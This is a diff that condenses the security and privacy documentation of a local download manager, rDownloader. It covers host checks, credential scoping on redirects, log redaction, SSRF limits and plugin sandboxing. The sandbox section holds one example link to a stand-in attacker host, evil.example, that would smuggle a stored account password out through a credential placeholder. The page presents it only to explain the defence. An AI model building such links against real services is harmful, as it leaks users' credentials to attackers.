@@ -1,8 +1,7 @@
 # Security and privacy
 
 rDownloader is local-first: it binds to `127.0.0.1:8710`, stores credentials encrypted, and sends
-nothing anywhere you did not configure. This page collects the guarantees, and the places where
-the design deliberately refuses to be convenient.
+nothing anywhere you did not configure. This page collects the guarantees.
 
 Signing in, sessions, tokens and permissions have their own page:
 [Accounts, sessions and permissions](accounts-sessions-and-permissions).
@@ -11,14 +10,13 @@ Signing in, sessions, tokens and permissions have their own page:
 
 - Binds **exclusively to `127.0.0.1`** unless told otherwise.
 - The administrator login set up on first run can be switched off for use **on this computer
-  only** — a deliberate choice, not the default. Only a request from this machine's loopback
-  address that no proxy forwarded gets in without the password; every other machine still signs
-  in.
+  only**. Only a request from this machine's loopback address that no proxy forwarded gets in
+  without the password; every other machine still signs in.
 - **Only names it knows.** Every request's host name is checked: IP addresses, `localhost` and the
   external URL's host always work, and so do names that exist only on the local network — a
   single label, `.local`, `.home.arpa` and `.internal`; other names only once they are listed under
-  **Allowed host names**. A web page on a stranger's domain can therefore not reach the service by pointing its
-  own name at `127.0.0.1` (DNS rebinding). See [Reverse proxy](reverse-proxy#allowed-host-names).
+  **Allowed host names**, so a stranger's web page cannot reach the service by pointing its own
+  name at `127.0.0.1` (DNS rebinding). See [Reverse proxy](reverse-proxy#allowed-host-names).
 - Remote access is meant to go through a **TLS reverse proxy**. See [Reverse proxy](reverse-proxy).
 - **There is no public multi-user or role management**, on purpose. Delegation is done with scoped
   tokens instead.
@@ -49,21 +47,16 @@ That includes:
 A provider account's credential is attached to a download only for the hosts that provider
 declares, and only over TLS:
 
-- **A credential does not follow a redirect to a foreign host.** Which credential to send is
-  decided again for the address the bytes actually come from, so an account's sign-in token never
-  reaches a host a redirect led to. This
-  covers the sign-in tokens of the cloud drives and the HTTP Basic pair that Seedr and Pixeldrain
-  accounts send with their downloads.
-- **A client secret is never sent as a token.** For providers where you register your own
-  application, the account holds the client secret and the token the sign-in obtained side by
-  side. A download always sends the token; an account whose sign-in has not produced one yet
-  sends nothing rather than the secret.
+- **A credential does not follow a redirect to a foreign host** — neither the cloud drives'
+  sign-in tokens nor the HTTP Basic pair Seedr and Pixeldrain accounts send.
+- **A client secret is never sent as a token.** An account whose sign-in has not produced a token
+  yet sends nothing rather than the secret.
 
 **The same holds for authentication profiles.** The scope of an
-[authentication profile](#authentication-profiles) is decided again for every address a request goes to — the first request and the transfer alike. A
-redirect within the profile's scope keeps the header, a redirect out of it loses it, and a header
-chosen for an `https` address is never sent over plain HTTP. Cookie profiles need no such check:
-their cookies stay bound to their domain, which is checked on every request.
+[authentication profile](#authentication-profiles) is checked for every address a request goes
+to: a redirect within the scope keeps the header, a redirect out of it loses it, and a header
+chosen for an `https` address is never sent over plain HTTP. A cookie profile's cookies stay bound
+to their domain on every request.
 
 ### The captcha solver key, specifically
 
@@ -76,19 +69,15 @@ endpoints must be **absolute `https` URLs**, so a typo cannot put the key on the
 in the extension and dropped again on the server, so they reach neither the database nor the API,
 events or logs. Only an explicit allowlist of harmless headers is kept.
 
-**The body of a form-based download is the one exception**, because reproducing the download is
-impossible without it. It is encrypted into the vault the moment it arrives, is never returned by
-any API, and is **not replayed until a person has approved that specific request**. Only its field
-names and size are ever displayed.
+**The body of a form-based download is the one exception**, because the download cannot be
+reproduced without it. It is encrypted into the vault on arrival, never returned by any API, and
+**not replayed until a person has approved that specific request**. Only its field names and size
+are displayed. The browser extension never sends a body — a download the page started with a
+`POST` stays with the browser — so such a body comes only from another API client.
 
-The browser extension **does not read request bodies at all** and never sends one: a download the
-page started with a `POST` is always left with the browser. The server side of the contract still
-accepts a body, for a client that has one; the extension is simply not such a client. See
-[Browser extension](browser-extension).
-
-A repeated request is **confined to the addresses that were approved for it**. The approval can be
-narrowed but never widened by a client, and the transfer verifies the address it actually reached
-— so neither a credential header nor a body can arrive at a host nobody approved.
+A repeated request is **confined to the addresses that were approved for it**; a client can narrow
+the approval but never widen it, so neither a credential header nor a body reaches a host nobody
+approved.
 
 See [The LinkGrabber](linkgrabber) and
 [Browser extension](browser-extension).
@@ -96,22 +85,21 @@ See [The LinkGrabber](linkgrabber) and
 ### A captcha answered in your browser
 
 A widget captcha is answered on the hoster's own page, through the extension. **The token is never
-stored, never shown in a notification and never logged**, in the extension or on the server, and
-neither is anything else about a captcha: tab ids, origin grants and notification ids live in the
-browser's session storage and never reach disk. The permission the extension asks for is that one
-page's origin, and it is released when the tab closes.
+stored, never shown in a notification and never logged**, in the extension or on the server; the
+extension keeps nothing about a captcha on disk. The permission it asks for is that one page's
+origin, released when the tab closes.
 
 ### A session handed over from your browser
 
 **Take over from browser** at a provider account asks the extension for the session your browser
-holds at that hoster. The site is always the one the provider's plugin declares; neither a web
-page nor the extension's popup can name another. Nothing is read until you press **Hand over this
-session** in the popup, which is also when the browser asks for the `cookies` permission and that
-one site — and both are given back after the read. Only cookies of that host, or of a domain above
-it, leave the browser, only to your paired rDownloader, and the service refuses the whole set if a
-single cookie lies outside the site. They are stored encrypted with the account, exactly as cookies
-typed into it. A capture token can answer or decline such a request, never start one or choose the
-account. See [Browser extension](browser-extension#handing-a-session-to-an-account).
+holds at that hoster. The site is always the one the provider's plugin declares; nobody else can
+name another. Nothing is read until you press **Hand over this session** in the popup, which is
+when the browser asks for the `cookies` permission for that one site — given back after the read.
+Only cookies of that host, or of a domain above it, leave the browser, only to your paired
+rDownloader, which refuses the whole set if a single cookie lies outside the site. They are stored
+encrypted with the account. A capture token can answer or decline such a request, never start one
+or choose the account. See
+[Browser extension](browser-extension#handing-a-session-to-an-account).
 
 ### A file handed over from a site you allowed
 
@@ -127,18 +115,16 @@ rDownloader request its own API. See
 
 ## Fetching a page by rule
 
-The rules that recognise release pages run inside the application, and the page they fetch is
-attacker-chosen input. Four guarantees bound what such a run can reach:
+The rules that recognise release pages fetch attacker-chosen pages. Four guarantees bound what
+such a run can reach:
 
-- **The ban on private ranges is checked against the resolved address**, never against the name —
-  and an IPv4 address hidden inside an IPv6 one is decoded and judged as the IPv4 address it is.
-- **The address that was checked is the address that is dialled.** The name is not resolved a
-  second time, so a record with a lifetime of zero cannot decide which host is actually reached.
-- **Redirects are reported, not followed**, so every hop is checked here rather than by the HTTP
-  client.
-- **There is no JavaScript interpreter, and there will not be one.** Base64, hex, rot13,
-  percent-encoding and concatenated string literals are decoded; what is genuinely a program ends
-  as a refusal with a stable code.
+- **The ban on private ranges is checked against the resolved address**, never the name — an IPv4
+  address hidden inside an IPv6 one included.
+- **The address that was checked is the address that is dialled**, so DNS rebinding cannot change
+  the host.
+- **Every redirect hop is checked** before it is followed.
+- **There is no JavaScript interpreter.** Base64, hex, rot13, percent-encoding and concatenated
+  string literals are decoded; what is genuinely a program ends as a refusal with a stable code.
 
 ## Authentication profiles
 
@@ -157,8 +143,8 @@ given to `yt-dlp` for a media download:
 
 - **A cookie for a public suffix is refused.** A row set for `com`, or for `co.uk` in a profile for
   `example.co.uk`, would reach every site under that suffix. It is checked against Mozilla's
-  Public Suffix List, built into the application rather than fetched, and nothing is stored: *A
-  cookie is set for a public suffix such as com or co.uk*.
+  Public Suffix List (built in), and nothing is stored: *A cookie is set for a public suffix such
+  as com or co.uk*.
 - **A cookie for a parent domain is accepted, but kept to the profile's host.** A browser hands a
   page its parent domain's cookies, so `.example.com` in a profile for `www.example.com` is
   normal — it goes to `www.example.com` only, not to every `*.example.com`.
@@ -167,29 +153,19 @@ given to `yt-dlp` for a media download:
 - **A pasted `Cookie:` header** reaches the profile's host only, unless the profile includes
   subdomains.
 
-**The check runs when the profile is saved**, not first when a download uses it, and again when
-an edit moves the profile to another host or changes its subdomain setting. A refused save keeps
-your input in the form and says what was wrong beneath it. In the `yt-dlp` cookie file, rows the
-rule refuses are left out rather than failing the download.
+**The check runs when the profile is saved**, and again when an edit changes its host or
+subdomain setting. A refused save keeps your input in the form and says what was wrong beneath
+it. In the `yt-dlp` cookie file, refused rows are left out rather than failing the download.
 
 ## Redaction
 
-Signed query parameters, `Authorization`, `Cookie` and secret-vault references are redacted
-**centrally** — where a failure is stored and published, in REST error bodies, and in logs.
+Signed query parameters (AWS, Azure and Google signed URLs included), `Authorization`, `Cookie`
+and secret-vault references are redacted in stored failures, REST error bodies and logs.
+Parameter **names** survive, so support output stays readable.
 
-Parameter **names** survive, so support output stays readable, and the redaction is **idempotent**:
-a value passing through several layers is not mangled further.
-
-**For the stored log this happens before storage, not before display.** Every message and every
-field value is redacted while the record is still being made, and a field whose *name* says it
-holds a credential is replaced whole. So there is no second copy on disk carrying what the log
-viewer does not show. A password inside an `ftp://user:password@host/` address goes with the
-userinfo; a token in a query string is replaced while the parameter's name survives.
-
-The test suite holds that line with canaries rather than trusting it: tokens, passwords in
-addresses, AWS, Azure and Google signed-URL parameters, `Authorization` and `Cookie` values and
-vault references are logged on purpose and then shown to be absent from the record, the database
-and the API response.
+**The log is redacted before it is stored, not only before display**, so no copy on disk holds
+what the log viewer does not show. A field whose *name* says it holds a credential is replaced
+whole; a password inside an `ftp://user:password@host/` address goes with the userinfo.
 
 ## What leaves this machine, and when
 
@@ -203,8 +179,7 @@ Nothing, unless you sent it.
 - **Trace export over OpenTelemetry is off by default** and needs an endpoint you name.
 - **Metadata enrichers are off by default**, because an enricher reaches a service outside this
   machine, and only links a plugin claims are sent at all.
-- **The interface's icons are part of the build.** Every icon is bundled, and none is fetched
-  from the internet, so the interface is complete without internet access.
+- **The interface fetches nothing from the internet** — every icon is bundled.
 
 See [Diagnostics and maintenance](diagnostics-and-maintenance).
 
@@ -215,26 +190,22 @@ rDownloader is asked to fetch — so none of them may point it at this machine. 
 never reaches a loopback address, the service's own address, a link-local or a cloud metadata
 address**, and it reaches **your own network only when you handed the document over yourself**.
 
-The rule holds all the way, not only at the online check: for the download itself, a mirror, an
-NZB such a link names when it is queued, and FTP, SFTP and WebDAV connections. The address is
-checked before the request and again when the connection opens; FTP and SFTP resolve the host once
-and connect only to the addresses checked, and FTP ignores the address a passive-mode reply names.
-yt-dlp, gallery-dl and streamlink are refused such an address before it is handed to them; what
-they do afterwards is their own.
+The rule holds for the online check, the download itself, mirrors, an NZB such a link names, and
+FTP, SFTP and WebDAV connections; FTP ignores the address a passive-mode reply names. yt-dlp,
+gallery-dl and streamlink are refused such an address before it is handed to them; what they do
+afterwards is their own.
 
 ## Tracker URLs and peer addresses
 
-**A private tracker's passkey never leaves the service.** Whether it sits in the userinfo, in a
-query parameter or embedded as a path segment, it is replaced before the URL reaches the API, an
-event or a log. The interface addresses a tracker by a **one-way id derived from it**, so an entry
-can be kept, reordered or removed without ever seeing its credential. Web-seed and proxy URLs are
-redacted the same way, and a tracker's own error text is truncated before it is shown.
+**A private tracker's passkey never leaves the service.** Whether it sits in the userinfo, a query
+parameter or a path segment, it is replaced before the URL reaches the API, an event or a log;
+the interface can still keep, reorder or remove the tracker without seeing it. Web-seed and proxy
+URLs are redacted the same way, and a tracker's own error text is truncated before it is shown.
 
 **A tracker URL comes out of a `.torrent` and is therefore attacker-controlled input.** A scrape
-resolves the host first and refuses loopback, link-local, unique-local, unspecified, broadcast and
-multicast targets, and follows no redirects — a hostile torrent cannot use rDownloader to reach a
-cloud metadata endpoint or a service bound locally. Private LAN ranges stay allowed, so a
-self-hosted tracker keeps working.
+refuses loopback, link-local, unique-local, unspecified, broadcast and multicast targets and
+follows no redirects, so a hostile torrent cannot reach a cloud metadata endpoint or a local
+service. Private LAN ranges stay allowed, so a self-hosted tracker keeps working.
 
 **Peer addresses are personal data of third parties.** They are never written to a log and never
 put into a persisted event, and the API masks them to their network prefix — IPv4 keeps three
@@ -244,7 +215,7 @@ addresses on.
 ## Transport security
 
 TLS through `rustls` with platform certificate validation, plus an optional **custom CA** under
-**Settings → Network**.
+**Settings → Network → Proxies & TLS**.
 
 A CA bundle that parses to nothing is **refused** rather than falling back to the public roots.
 
@@ -255,11 +226,8 @@ grants declared per plugin and a strict network allowlist. **No WASI imports** a
 distributed plugins.
 
 **The allowlist holds for every hop of a redirect.** A plugin reaches only the hosts its manifest
-names, or the one host a notification destination names. When a server the plugin may reach
-answers with a redirect, the next address is checked before it is followed; a redirect off the
-allowed hosts is refused and never requested, so the request — body included — cannot be passed on
-to a host the plugin was never granted. `Authorization` and cookies are dropped on any change of
-host besides.
+names, or the one host a notification destination names; a redirect off those hosts is refused
+and never requested. `Authorization` and cookies are dropped on any change of host besides.
 
 Trust is per role — an application release, a plugin, the tool manifest, a repository index, the
 site-rule pack — and a key trusted for one signs nothing under another. **A single bad package can
@@ -274,20 +242,17 @@ and permissions, or nothing is installed. An automatic update installs only unde
 trusted key and never grants a permission the installed version lacks; that one waits for your
 review. See [Installing and trust](installing-and-trust#plugin-repositories).
 
-Where a provider encrypts on the client, **the key never reaches the provider**: no request such a
-plugin makes carries it, the application keeps it in the vault, decrypts the stream itself, and
-nothing written down, logged, broadcast or displayed carries it.
+Where a provider encrypts on the client (MEGA), **the key never reaches the provider**: no
+request the plugin makes carries it; the application keeps it in the vault, decrypts the stream itself, and never logs,
+broadcasts or displays it.
 
 ### A credential placeholder counts only where the plugin wrote it
 
 A plugin never holds a stored credential. It writes a placeholder such as `{{secret}}` into its
 request, and the sandbox fills in the value on the way out, only for the hosts the plugin's
-manifest allows. A placeholder inside a value the plugin copied from somewhere else must never be
-filled in: a link like `https://evil.example/f?x={{secret:linksnappy_password}}` handed to a
-LinkSnappy account would go to LinkSnappy with the account password in it, and LinkSnappy would
-then fetch that address from whoever had made it; a TorBox remote job's address or magnet, or a
-`.torrent` file, could carry the TorBox API key to a site or tracker the same way. Three rules
-prevent it:
+manifest allows. A placeholder in text from somewhere else must never be filled in: a link like
+`https://evil.example/f?x={{secret:linksnappy_password}}` handed to a LinkSnappy account would
+otherwise carry the account password to whoever made it. Three rules prevent it:
 
 - **An address carrying a placeholder is refused.** A link, magnet or other address with `{{` in
   it — as written, or hidden under several layers of percent-encoding — never reaches a plugin.
@@ -332,22 +297,16 @@ does not reach them. See [Post-processing](post-processing#what-a-script-inherit
 
 ## Crash safety
 
-Being interrupted mid-write costs time, not data — and the test suite proves it rather than
-assuming it. The instant that matters, bytes on disk the database has not recorded yet, lasts
-microseconds and cannot be hit by timing, so it is named as a **crash point** and a test stops the
-code exactly there.
-
-Each case asserts that no byte is counted as confirmed without having been fetched, that nothing
-before a checkpoint is rewritten, and that the resumed file is byte-for-byte what an uninterrupted
-download would have produced.
+Being interrupted mid-write costs time, not data: no byte is counted as confirmed without having
+been fetched, nothing before a checkpoint is rewritten, and the resumed file is byte-for-byte what
+an uninterrupted download would have produced. The test suite stops the code at each such point
+to prove it.
 
 ## Reporting a vulnerability
 
 Through a **private vulnerability report** on GitHub: the repository's **Security** tab, then
-**Report a vulnerability**. The security policy states what belongs
-in a report, how long an acknowledgement realistically takes for a project with one maintainer,
-and which version gets fixes — the most recent one, because a backport branch nobody tests is
-worse than an honest "upgrade".
+**Report a vulnerability**. The security policy states what belongs in a report, how long an
+acknowledgement takes, and which version gets fixes — the most recent one.
 
 It also lists the things that **look** like findings and are not:
 
